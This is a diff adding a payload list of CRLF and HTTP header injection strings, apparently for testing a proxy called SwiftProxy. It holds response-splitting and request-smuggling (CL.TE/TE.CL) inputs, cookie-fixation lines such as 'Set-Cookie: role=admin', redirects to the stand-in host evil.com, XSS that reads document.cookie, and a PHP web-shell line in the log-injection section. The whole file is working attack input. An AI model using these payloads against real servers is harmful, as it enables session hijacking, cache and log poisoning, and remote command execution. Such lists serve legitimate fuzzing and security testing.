@@ -1,0 +1,86 @@
+# SwiftProxy CRLF / HTTP Header Injection Payloads
+# Covers: Response splitting, header injection, request smuggling
+
+# ── Basic CRLF Injection ──
+%0d%0a
+%0d%0aInjected-Header: value
+%0a
+%0d
+%0d%0a
+%0aInjected-Header: value
+%0dInjected-Header: value
+%0d%0aSet-Cookie: test=injected
+%0d%0aLocation: http://evil.com
+%0d%0a%0d%0a<html><script>alert(1)</script></html>
+%0d%0aSet-Cookie: session=injected; path=/
+%0d%0aContent-Length: 0%0d%0a%0d%0aHTTP/1.1 200 OK%0d%0aContent-Type: text/html%0d%0a%0d%0a<html>injected</html>
+
+# ── HTTP Response Splitting ──
+%0d%0aHTTP/1.1 200 OK%0d%0a
+%0aHTTP/1.1 200 OK%0a
+%0d%0aHTTP/1.1 302 Found%0d%0aLocation: http://evil.com%0d%0aContent-Length: 0%0d%0a%0d%0a
+%0d%0aContent-Length: 0%0d%0a%0d%0aHTTP/1.1 200 OK%0d%0aContent-Type: text/html%0d%0aContent-Length: 23%0d%0a%0d%0a<html>injected</html>
+%0d%0aContent-Type: text/html%0d%0aContent-Length: 45%0d%0a%0d%0a<script>alert(document.cookie)</script>
+%0d%0aTransfer-Encoding: chunked%0d%0a%0d%0a0%0d%0a%0d%0a
+
+# ── Header Injection Variants ──
+X-Injected: test%0d%0aX-Injected2: test2
+X-Injected: test%0aX-Injected2: test2
+%0d%0aX-Custom: injected
+%0aX-Custom: injected
+%0d%0a%0d%0aSet-Cookie: session=injected
+%0d%0a%0d%0aLocation: http://evil.com
+X-Forwarded-For: 127.0.0.1%0d%0aSet-Cookie: admin=true
+X-Forwarded-Host: evil.com%0d%0aSet-Cookie: auth_token=injected
+User-Agent: Mozilla/5.0%0d%0aSet-Cookie: debug=true
+Referer: http://evil.com%0d%0aSet-Cookie: test=injected
+Cookie: session=abc%0d%0aSet-Cookie: admin=true
+
+# ── Newline Injection in Headers ──
+Injected: value\r\nX-Second: second
+Injected: value\nX-Second: second
+Injected: value\rX-Second: second
+Injected: value\r\n\r\nInjected-Body: yes
+Injected: value\n\nInjected-Body: yes
+X-Custom: value\r\nSet-Cookie: stolen=cookie
+X-Custom: value\nSet-Cookie: stolen=cookie
+
+# ── URL Encoded CRLF (for path/query injection) ──
+%20%0d%0a
+%20%0a
+%20%0d%0aInjected:
+%20%0aInjected:
+%20%0d%0aSet-Cookie:%20test%3Dcookie
+%20%0d%0aLocation:%20http://evil.com
+%20%0d%0aContent-Length:%200%0d%0a%0d%0a
+%20%0d%0aSet-Cookie:%20admin%3Dtrue
+%20%0d%0a%0d%0a%3Cscript%3Ealert(1)%3C/script%3E
+%0d%0a%0d%0aSet-Cookie:%20admin%3Dtrue
+?%0d%0aSet-Cookie:%20test%3Dcookie
+/%0d%0aSet-Cookie:%20test%3Dcookie
+#%0d%0aSet-Cookie:%20test%3Dcookie
+%0d%0a%0d%0aSet-Cookie:%20session%3Dinjected
+%0d%0a%0d%0aHTTP/1.1%20404%20Not%20Found%0d%0aContent-Type:%20text/html%0d%0a%0d%0aNot%20Found
+
+# ── Cookie Injection via CRLF ──
+%0d%0aSet-Cookie: session=injected
+%0d%0aSet-Cookie: admin=true
+%0d%0aSet-Cookie: auth_token=abc123
+%0d%0aSet-Cookie: csrf=bypassed
+%0d%0aSet-Cookie: user_id=1
+%0d%0aSet-Cookie: role=admin
+%0d%0aSet-Cookie: debug=1
+%0d%0aSet-Cookie: PHPSESSID=injected
+
+# ── CRLF in Log Injection ──
+%0d%0a%0d%0a<script>alert('log_injection')</script>
+%0d%0a%0d%0a<?php system($_GET['c']);?>
+%0d%0a%0d%0aUser logged in as admin
+%0d%0a%0d%0a[ERROR] SQL Injection detected
+%0d%0a%0d%0aFake error message injected
+
+# ── HTTP Request Smuggling (CL.TE / TE.CL) ──
+Content-Length: 13%0d%0aTransfer-Encoding: chunked%0d%0a%0d%0a0%0d%0a%0d%0a
+Transfer-Encoding: chunked%0d%0aContent-Length: 4%0d%0a%0d%0a0%0d%0a%0d%0a
+Transfer-Encoding: chunked%0d%0aContent-Length: 0%0d%0a%0d%0a0%0d%0a%0d%0a
+Content-Length: 0%0d%0aTransfer-Encoding: chunked%0d%0a%0d%0a0%0d%0a%0d%0a
